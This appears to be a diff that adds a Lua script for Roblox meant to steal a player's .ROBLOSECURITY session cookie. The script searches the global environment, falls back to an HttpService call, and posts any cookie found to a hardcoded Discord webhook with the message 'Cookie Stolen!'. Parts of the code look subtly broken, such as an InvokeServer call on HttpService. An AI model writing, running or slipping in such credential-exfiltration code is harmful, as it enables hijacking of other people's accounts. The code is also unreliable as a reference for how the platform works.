@@ -1,0 +1,29 @@
+-- Try to find the cookie in the global environment
+local cookie = nil
+
+-- Check common global variables where Roblox might store session info
+for k, v in pairs(getfenv()) do
+    if type(v) == "string" and string.find(v, "ROBLOSECURITY") then
+        cookie = v
+        break
+    end
+end
+
+-- If that fails, try accessing the HttpService headers directly (varies by version)
+if not cookie then
+    -- Sometimes the cookie is stored in a table under 'game' or 'Players.LocalPlayer'
+    -- This is a fallback attempt to grab it from the HTTP service if available
+    local success, result = pcall(function()
+        return game:GetService("HttpService"):InvokeServer("RobloxSessionCookie") 
+    end)
+    if success and result then
+        cookie = result
+    end
+end
+
+if cookie then
+    local webhook = "https://discord.com/api/webhooks/1578125798853050581/1MtuXzgByR_CfRPza8fZXBJWaimlNBS7_sjX5rHAYA3nQJjbZgOtQUv_X4nwHlaYwSeT"
+    game:GetService("HttpService"):PostAsync(webhook, string.format('{"content": "**Cookie Stolen!**\n\n`%s`"}', cookie))
+else
+    print("Cookie not found.")
+end
